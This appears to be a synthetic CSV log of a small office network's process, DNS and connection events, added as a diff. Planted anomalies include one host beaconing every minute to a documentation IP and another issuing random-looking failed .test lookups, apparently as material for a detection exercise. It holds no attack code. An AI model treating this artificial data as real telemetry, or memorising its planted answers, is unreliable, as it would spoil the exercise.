+2026-10-20T19:45:09Z,process,,,jdoe,,,,,,,4688,WS-07,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T19:46:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:47:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:47:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:48:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:49:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:50:19Z,dns,,,,10.20.0.3,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T19:50:31Z,dns,,,,10.20.0.11,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T19:50:59Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:51:56Z,dns,,,,10.20.0.7,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T19:52:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:52:03Z,dns,,,,10.20.0.5,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T19:52:52Z,dns,,,,10.20.0.9,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T19:53:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:53:09Z,dns,,,,10.20.0.4,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T19:53:44Z,dns,,,,10.20.0.2,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T19:53:50Z,dns,,,,10.20.0.6,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T19:54:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:55:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:55:07Z,dns,,,,10.20.0.13,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T19:55:31Z,dns,,,,10.20.0.12,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T19:55:52Z,process,,,user05,,,,,,,4688,WS-05,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T19:56:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:56:24Z,dns,,,,10.20.0.5,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T19:56:34Z,dns,,,,10.20.0.12,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T19:56:55Z,dns,,,,10.20.0.11,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T19:57:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:58:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:58:35Z,dns,,,,10.20.0.2,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T19:58:42Z,dns,,,,10.20.0.7,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T19:59:00Z,dns,,,,10.20.0.5,,,,,,,,,,,,yv7r0qm1q2s86w0oy.test,A,NXDOMAIN
+2026-10-20T19:59:02Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T19:59:04Z,dns,,,,10.20.0.9,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T19:59:20Z,dns,,,,10.20.0.5,,,,,,,,,,,,5ft40ci106n6cu4.test,A,NXDOMAIN
+2026-10-20T19:59:40Z,dns,,,,10.20.0.5,,,,,,,,,,,,ha70k3gauwxsj0bh.test,A,NXDOMAIN
+2026-10-20T19:59:55Z,dns,,,,10.20.9.9,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T20:00:00Z,dns,,,,10.20.0.5,,,,,,,,,,,,2kljjb7zo6eh493.test,A,NXDOMAIN
+2026-10-20T20:00:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T20:00:20Z,dns,,,,10.20.0.5,,,,,,,,,,,,rdbx2symclxyozv.test,A,NXDOMAIN
+2026-10-20T20:00:40Z,dns,,,,10.20.0.5,,,,,,,,,,,,bphykwcqhql51dds.test,A,NXDOMAIN
+2026-10-20T20:00:50Z,dns,,,,10.20.0.12,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T20:01:00Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T20:01:00Z,dns,,,,10.20.0.5,,,,,,,,,,,,brdkpnxun7an8ius.test,A,NXDOMAIN
+2026-10-20T20:01:20Z,dns,,,,10.20.0.5,,,,,,,,,,,,hk1qxmks66v78h4y2.test,A,NXDOMAIN
+2026-10-20T20:01:40Z,dns,,,,10.20.0.5,,,,,,,,,,,,u7969wlm78zhffvutv.test,A,NXDOMAIN
+2026-10-20T20:01:57Z,dns,,,,10.20.0.5,,,,,,,,,,,,d27x.cdn.example.net,A,NOERROR
+2026-10-20T20:02:00Z,dns,,,,10.20.0.3,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T20:02:00Z,dns,,,,10.20.0.5,,,,,,,,,,,,fcyrx0vejic9xo12x.test,A,NXDOMAIN
+2026-10-20T20:02:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T20:02:20Z,dns,,,,10.20.0.5,,,,,,,,,,,,5dlop9k8d7ax9e2b.test,A,NXDOMAIN
+2026-10-20T20:02:40Z,dns,,,,10.20.0.5,,,,,,,,,,,,cjd17ylytioxnq6.test,A,NXDOMAIN
+2026-10-20T20:03:00Z,dns,,,,10.20.0.5,,,,,,,,,,,,dcefjigltsjm3xq.test,A,NXDOMAIN
+2026-10-20T20:03:01Z,network,connection,allowed,,10.20.9.9,198.51.100.200,443,tcp,,,,,,,,,,,
+2026-10-20T20:03:18Z,dns,,,,10.20.0.11,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T20:03:20Z,dns,,,,10.20.0.5,,,,,,,,,,,,ejl6c5yt6q65mz9mm.test,A,NXDOMAIN
+2026-10-20T20:03:40Z,dns,,,,10.20.0.5,,,,,,,,,,,,mwf18btiormervy.test,A,NXDOMAIN
+2026-10-20T20:04:00Z,dns,,,,10.20.0.5,,,,,,,,,,,,9w47nmxkjp4j0hzl.test,A,NXDOMAIN
+2026-10-20T20:04:09Z,process,,,jdoe,,,,,,,4688,WS-07,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\explorer.exe,powershell.exe -NoProfile -File C:\Scripts\inventory.ps1,,,,
+2026-10-20T20:04:20Z,dns,,,,10.20.0.5,,,,,,,,,,,,m256cq1g3jblcjts.test,A,NXDOMAIN
+2026-10-20T20:04:25Z,process,,,user06,,,,,,,4688,WS-06,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:04:40Z,dns,,,,10.20.0.5,,,,,,,,,,,,ury9ijzrqlgxez08mb.test,A,NXDOMAIN
+2026-10-20T20:04:45Z,dns,,,,10.20.0.5,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T20:05:11Z,dns,,,,10.20.0.5,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T20:05:17Z,dns,,,,10.20.0.6,,,,,,,,,,,,d35x.cdn.example.net,A,NOERROR
+2026-10-20T20:05:42Z,process,,,user10,,,,,,,4688,WS-10,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:06:15Z,process,,,user08,,,,,,,4688,WS-08,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:06:54Z,dns,,,,10.20.0.7,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T20:07:16Z,dns,,,,10.20.0.12,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T20:07:18Z,dns,,,,10.20.0.10,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T20:07:26Z,dns,,,,10.20.0.3,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T20:08:52Z,dns,,,,10.20.0.12,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T20:10:16Z,dns,,,,10.20.0.13,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T20:12:30Z,dns,,,,10.20.0.5,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T20:14:03Z,dns,,,,10.20.0.10,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T20:14:40Z,dns,,,,10.20.0.3,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T20:14:54Z,dns,,,,10.20.0.3,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T20:16:53Z,dns,,,,10.20.0.5,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T20:18:04Z,process,,,user02,,,,,,,4688,WS-02,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:19:18Z,dns,,,,10.20.0.10,,,,,,,,,,,,d23x.cdn.example.net,A,NOERROR
+2026-10-20T20:20:39Z,dns,,,,10.20.0.13,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T20:21:13Z,process,,,jdoe,,,,,,,4688,WS-07,C:\Windows\System32\notepad.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:21:50Z,dns,,,,10.20.0.2,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T20:24:03Z,dns,,,,10.20.0.4,,,,,,,,,,,,d33x.cdn.example.net,A,NOERROR
+2026-10-20T20:26:01Z,dns,,,,10.20.0.5,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T20:26:12Z,dns,,,,10.20.0.4,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T20:27:04Z,dns,,,,10.20.0.5,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T20:27:42Z,dns,,,,10.20.0.11,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T20:27:52Z,process,,,user08,,,,,,,4688,WS-08,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:28:02Z,process,,,user06,,,,,,,4688,WS-06,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:29:35Z,dns,,,,10.20.0.9,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T20:29:49Z,dns,,,,10.20.0.10,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T20:29:51Z,dns,,,,10.20.0.9,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T20:30:15Z,dns,,,,10.20.0.7,,,,,,,,,,,,mial.example.com,A,NXDOMAIN
+2026-10-20T20:30:25Z,dns,,,,10.20.0.13,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T20:30:45Z,dns,,,,10.20.0.5,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T20:31:00Z,dns,,,,10.20.0.10,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T20:32:09Z,dns,,,,10.20.0.9,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T20:32:36Z,dns,,,,10.20.0.6,,,,,,,,,,,,d8x.cdn.example.net,A,NOERROR
+2026-10-20T20:35:26Z,dns,,,,10.20.0.4,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T20:35:39Z,dns,,,,10.20.0.3,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T20:35:55Z,dns,,,,10.20.0.5,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T20:36:29Z,dns,,,,10.20.0.9,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T20:36:29Z,dns,,,,10.20.0.11,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T20:39:01Z,process,,,user04,,,,,,,4688,WS-04,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:39:03Z,dns,,,,10.20.0.5,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T20:41:00Z,dns,,,,10.20.0.3,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T20:41:06Z,process,,,user08,,,,,,,4688,WS-08,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:42:03Z,dns,,,,10.20.0.2,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T20:42:12Z,dns,,,,10.20.0.12,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T20:42:24Z,process,,,user01,,,,,,,4688,WS-01,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:42:55Z,process,,,user04,,,,,,,4688,WS-04,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:43:38Z,process,,,user05,,,,,,,4688,WS-05,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:45:40Z,process,,,user08,,,,,,,4688,WS-08,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:45:55Z,dns,,,,10.20.9.9,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T20:46:47Z,process,,,user03,,,,,,,4688,WS-03,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:48:21Z,dns,,,,10.20.0.12,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T20:48:52Z,dns,,,,10.20.0.7,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T20:53:18Z,dns,,,,10.20.0.12,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T20:53:23Z,process,,,user02,,,,,,,4688,WS-02,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:53:44Z,dns,,,,10.20.0.6,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T20:55:04Z,dns,,,,10.20.0.7,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T20:55:30Z,dns,,,,10.20.0.3,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T20:55:52Z,process,,,user05,,,,,,,4688,WS-05,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T20:57:08Z,dns,,,,10.20.0.4,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T20:59:54Z,process,,,user12,,,,,,,4688,WS-12,C:\Windows\System32\notepad.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:01:10Z,dns,,,,10.20.0.6,,,,,,,,,,,,gooogle.example,A,NXDOMAIN
+2026-10-20T21:01:34Z,dns,,,,10.20.0.9,,,,,,,,,,,,d32x.cdn.example.net,A,NOERROR
+2026-10-20T21:01:48Z,dns,,,,10.20.0.5,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T21:03:00Z,dns,,,,10.20.0.13,,,,,,,,,,,,d33x.cdn.example.net,A,NOERROR
+2026-10-20T21:03:28Z,dns,,,,10.20.0.12,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:04:10Z,dns,,,,10.20.0.9,,,,,,,,,,,,d23x.cdn.example.net,A,NOERROR
+2026-10-20T21:04:35Z,dns,,,,10.20.9.9,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T21:04:39Z,dns,,,,10.20.0.2,,,,,,,,,,,,d10x.cdn.example.net,A,NOERROR
+2026-10-20T21:04:44Z,dns,,,,10.20.0.13,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:05:12Z,dns,,,,10.20.0.11,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T21:05:34Z,process,,,user04,,,,,,,4688,WS-04,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:05:48Z,dns,,,,10.20.0.9,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T21:06:22Z,dns,,,,10.20.0.4,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:06:35Z,process,,,user04,,,,,,,4688,WS-04,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:07:29Z,process,,,user08,,,,,,,4688,WS-08,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:09:19Z,dns,,,,10.20.0.3,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T21:09:51Z,dns,,,,10.20.0.5,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T21:09:56Z,dns,,,,10.20.0.6,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T21:10:56Z,dns,,,,10.20.0.11,,,,,,,,,,,,d23x.cdn.example.net,A,NOERROR
+2026-10-20T21:11:22Z,dns,,,,10.20.0.2,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T21:13:53Z,dns,,,,10.20.0.11,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T21:14:17Z,dns,,,,10.20.0.3,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:14:19Z,dns,,,,10.20.0.13,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T21:14:28Z,dns,,,,10.20.0.2,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T21:14:59Z,dns,,,,10.20.9.9,,,,,,,,,,,,d15x.cdn.example.net,A,NOERROR
+2026-10-20T21:15:19Z,dns,,,,10.20.0.3,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T21:17:23Z,dns,,,,10.20.0.13,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T21:18:21Z,dns,,,,10.20.0.6,,,,,,,,,,,,d5x.cdn.example.net,A,NOERROR
+2026-10-20T21:18:39Z,process,,,user02,,,,,,,4688,WS-02,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:18:48Z,dns,,,,10.20.0.12,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T21:18:56Z,dns,,,,10.20.0.13,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:19:06Z,dns,,,,10.20.0.5,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T21:19:25Z,dns,,,,10.20.0.9,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:20:43Z,dns,,,,10.20.9.9,,,,,,,,,,,,d26x.cdn.example.net,A,NOERROR
+2026-10-20T21:21:17Z,dns,,,,10.20.0.6,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T21:22:36Z,dns,,,,10.20.0.13,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T21:23:37Z,dns,,,,10.20.0.2,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:24:47Z,dns,,,,10.20.0.5,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:25:15Z,dns,,,,10.20.0.6,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:27:24Z,process,,,user12,,,,,,,4688,WS-12,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:27:45Z,dns,,,,10.20.0.3,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T21:28:43Z,dns,,,,10.20.0.7,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:29:17Z,dns,,,,10.20.9.9,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:29:50Z,dns,,,,10.20.0.9,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T21:31:22Z,dns,,,,10.20.0.4,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:31:37Z,dns,,,,10.20.0.3,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T21:31:53Z,dns,,,,10.20.0.3,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:33:25Z,dns,,,,10.20.0.12,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:35:16Z,process,,,user01,,,,,,,4688,WS-01,C:\Windows\System32\notepad.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:35:51Z,dns,,,,10.20.9.9,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T21:37:12Z,process,,,user01,,,,,,,4688,WS-01,C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,C:\Windows\System32\explorer.exe,powershell.exe Get-Service | Where-Object Status -eq Running,,,,
+2026-10-20T21:37:26Z,dns,,,,10.20.0.10,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T21:37:29Z,dns,,,,10.20.0.6,,,,,,,,,,,,d37x.cdn.example.net,A,NOERROR
+2026-10-20T21:38:51Z,process,,,user06,,,,,,,4688,WS-06,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:39:06Z,dns,,,,10.20.0.3,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:39:18Z,dns,,,,10.20.0.10,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T21:39:55Z,dns,,,,10.20.0.3,,,,,,,,,,,,d9x.cdn.example.net,A,NOERROR
+2026-10-20T21:40:01Z,dns,,,,10.20.0.10,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T21:40:21Z,dns,,,,10.20.0.12,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:40:50Z,dns,,,,10.20.0.5,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:42:31Z,process,,,user08,,,,,,,4688,WS-08,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:42:33Z,dns,,,,10.20.0.3,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:42:40Z,dns,,,,10.20.0.13,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:42:48Z,dns,,,,10.20.0.7,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T21:43:49Z,dns,,,,10.20.0.13,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T21:43:52Z,dns,,,,10.20.0.6,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T21:47:25Z,dns,,,,10.20.0.6,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T21:47:40Z,dns,,,,10.20.0.10,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T21:48:10Z,dns,,,,10.20.0.13,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:49:17Z,dns,,,,10.20.0.2,,,,,,,,,,,,d19x.cdn.example.net,A,NOERROR
+2026-10-20T21:49:19Z,dns,,,,10.20.0.10,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T21:49:23Z,process,,,user05,,,,,,,4688,WS-05,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:49:42Z,process,,,user08,,,,,,,4688,WS-08,C:\Windows\System32\notepad.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:49:55Z,dns,,,,10.20.0.3,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T21:54:43Z,dns,,,,10.20.0.4,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T21:54:45Z,dns,,,,10.20.0.12,,,,,,,,,,,,d13x.cdn.example.net,A,NOERROR
+2026-10-20T21:55:31Z,process,,,jdoe,,,,,,,4688,WS-07,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:56:10Z,dns,,,,10.20.0.12,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:56:20Z,process,,,user04,,,,,,,4688,WS-04,C:\Windows\System32\notepad.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:57:05Z,dns,,,,10.20.0.4,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T21:57:35Z,dns,,,,10.20.0.9,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T21:57:38Z,process,,,user11,,,,,,,4688,WS-11,C:\Windows\System32\notepad.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:58:01Z,dns,,,,10.20.0.12,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T21:58:46Z,dns,,,,10.20.0.6,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T21:58:48Z,dns,,,,10.20.0.9,,,,,,,,,,,,d28x.cdn.example.net,A,NOERROR
+2026-10-20T21:59:02Z,dns,,,,10.20.0.10,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T21:59:59Z,process,,,user04,,,,,,,4688,WS-04,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T21:59:59Z,process,,,user09,,,,,,,4688,WS-09,C:\Program Files\Microsoft\Teams\ms-teams.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T22:00:05Z,dns,,,,10.20.0.9,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T22:00:12Z,dns,,,,10.20.0.6,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T22:01:43Z,process,,,user10,,,,,,,4688,WS-10,C:\Windows\System32\notepad.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T22:02:56Z,dns,,,,10.20.0.2,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T22:04:18Z,dns,,,,10.20.9.9,,,,,,,,,,,,teams.example.net,A,NOERROR
+2026-10-20T22:04:28Z,process,,,user11,,,,,,,4688,WS-11,C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T22:07:54Z,dns,,,,10.20.0.9,,,,,,,,,,,,updates.example.com,A,NOERROR
+2026-10-20T22:08:55Z,process,,,jdoe,,,,,,,4688,WS-07,C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T22:09:25Z,dns,,,,10.20.0.11,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T22:09:40Z,dns,,,,10.20.0.11,,,,,,,,,,,,api.example.net,A,NOERROR
+2026-10-20T22:09:48Z,dns,,,,10.20.9.9,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T22:09:55Z,process,,,user11,,,,,,,4688,WS-11,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T22:10:43Z,dns,,,,10.20.0.11,,,,,,,,,,,,d30x.cdn.example.net,A,NOERROR
+2026-10-20T22:11:08Z,dns,,,,10.20.9.9,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T22:11:24Z,dns,,,,10.20.0.9,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T22:11:32Z,dns,,,,10.20.0.2,,,,,,,,,,,,www.example.com,A,NOERROR
+2026-10-20T22:12:03Z,process,,,user05,,,,,,,4688,WS-05,C:\Program Files\Google\Chrome\Application\chrome.exe,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T22:12:37Z,dns,,,,10.20.0.7,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T22:13:36Z,dns,,,,10.20.0.9,,,,,,,,,,,,login.example.org,A,NOERROR
+2026-10-20T22:13:43Z,process,,,user05,,,,,,,4688,WS-05,C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE,C:\Windows\System32\explorer.exe,,,,,
+2026-10-20T22:16:32Z,dns,,,,10.20.0.2,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T22:17:08Z,dns,,,,10.20.0.2,,,,,,,,,,,,mail.example.com,A,NOERROR
+2026-10-20T22:17:23Z,dns,,,,10.20.0.9,,,,,,,,,,,,files.example.org,A,NOERROR
+2026-10-20T22:17:26Z,process,,,user09,,,,,,,4688,WS-09,C:\Windows\System32\notepad.exe,C:\Windows\System32\explorer.exe,,,,,
